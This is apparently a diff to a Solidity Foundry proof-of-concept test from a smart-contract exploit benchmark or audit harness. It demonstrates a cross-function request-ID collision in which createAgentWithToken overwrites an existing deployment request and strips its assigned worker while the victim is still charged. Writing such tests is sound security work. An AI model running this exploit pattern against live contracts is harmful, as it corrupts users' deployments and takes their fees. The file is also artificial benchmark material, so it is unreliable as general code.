@@ -1,70 +1,69 @@
 // SPDX-License-Identifier: UNLICENSED
 pragma solidity ^0.8.26;
-
 import "./ExhibitHarness.sol";
 
 contract Exploit_205_L11_r1 is ExhibitHarness {
-    address private constant USER = address(0xB0B);
-    address private constant WORKER = address(0xCAFE);
-
-    function _setupZeroCostPayment() private {
-        blueprint.addPaymentAddress(address(mockToken));
-        blueprint.setCreateAgentTokenCost(address(mockToken), 0);
-
-        mockToken.mint(USER, 1e18);
-        vm.prank(USER);
-        mockToken.approve(address(blueprint), type(uint256).max);
-    }
-
-    function _firstRequest() private returns (bytes32) {
-        vm.prank(USER);
-        return blueprint.createAgentWithToken(
-            projectId,
-            "proposal",
-            address(0),
-            "url1",
-            address(mockToken)
-        );
-    }
-
     function exploit() internal override {
         _impact("token_decimals", 18);
         _impact("cond_admin_action", 1);
+        _impact("cond_specific_timing", 1);
 
-        _setupZeroCostPayment();
+        address victim = address(0xBEEF);
+        address attacker = address(0xCAFE);
+        _victim(victim);
+        _attacker(attacker);
+        _protocol(address(blueprint));
+        _measureToken(address(mockToken));
 
-        bytes32 req1 = _firstRequest();
+        _setupPayment(victim);
 
-        bool secondOk;
-        bytes32 req2;
+        bytes32 pid = keccak256("cross-function-collision");
+        string memory proposal = "base64-proposal";
+        string memory url1 = "https://one.example";
+        string memory url2 = "https://two.example";
 
-        vm.prank(USER);
-        try blueprint.createAgentWithToken(
-            projectId,
-            "proposal",
-            address(0),
-            "url2",
-            address(mockToken)
-        ) returns (bytes32 id) {
-            secondOk = true;
-            req2 = id;
-        } catch {
-            secondOk = false;
-        }
+        // Victim creates a deployment request (project is created here).
+        vm.prank(victim);
+        bytes32 firstReq = blueprint.createProjectIDAndDeploymentRequest(pid, proposal, url1);
 
-        assertTrue(secondOk, "duplicate request reverted");
-        assertEq(req2, req1, "requestID did not collide");
+        // Worker picks up the first request.
+        vm.prank(workerAddress);
+        blueprint.submitDeploymentRequest(pid, firstReq);
 
-        (, , bytes32[] memory ids) = blueprint.getProjectInfo(projectId);
-        assertEq(ids.length, 2, "deployment list length");
-        assertEq(ids[0], ids[1], "duplicate request id in list");
+        (, address deployWorkerBefore) = _deploymentStatus(firstReq);
+        assertEq(deployWorkerBefore, workerAddress, "worker not assigned before attack");
 
-        vm.prank(WORKER);
-        blueprint.submitDeploymentRequest(projectId, req1);
+        // Attack: same projectId/proposal, different serverURL. If the hardcoded
+        // index 0 collides, this succeeds and overwrites the first request.
+        vm.prank(victim);
+        (bool ok,) = address(blueprint).call(
+            abi.encodeWithSignature(
+                "createAgentWithToken(bytes32,string,address,string,address)",
+                pid, proposal, address(0), url2, address(mockToken)
+            )
+        );
+        assertTrue(ok, "createAgentWithToken reverted; no cross-function overwrite");
 
-        vm.prank(WORKER);
-        blueprint.submitProofOfDeployment(projectId, req1, "proof");
+        (, address deployWorkerAfter) = _deploymentStatus(firstReq);
+        assertTrue(deployWorkerAfter != workerAddress, "first request was not overwritten");
 
-        assertEq(blueprint.getDeploymentProof(req1), "proof", "proof not stored");
+        assertEq(mockToken.balanceOf(victim), 900, "victim did not pay create-agent fee");
+    }
+
+    function _setupPayment(address victim) private {
+        blueprint.addPaymentAddress(address(mockToken));
+        blueprint.setCreateAgentTokenCost(address(mockToken), 100);
+        blueprint.setUpdateCreateAgentTokenCost(address(mockToken), 50);
+        mockToken.mint(victim, 1000);
+        vm.prank(victim);
+        mockToken.approve(address(blueprint), type(uint256).max);
+    }
+
+    function _deploymentStatus(bytes32 requestID) private view returns (uint8 status, address deployWorker) {
+        (bool ok, bytes memory data) = address(blueprint).staticcall(
+            abi.encodeWithSignature("requestDeploymentStatus(bytes32)", requestID)
+        );
+        require(ok, "status read failed");
+        (status, deployWorker) = abi.decode(data, (uint8, address));
     }
 }
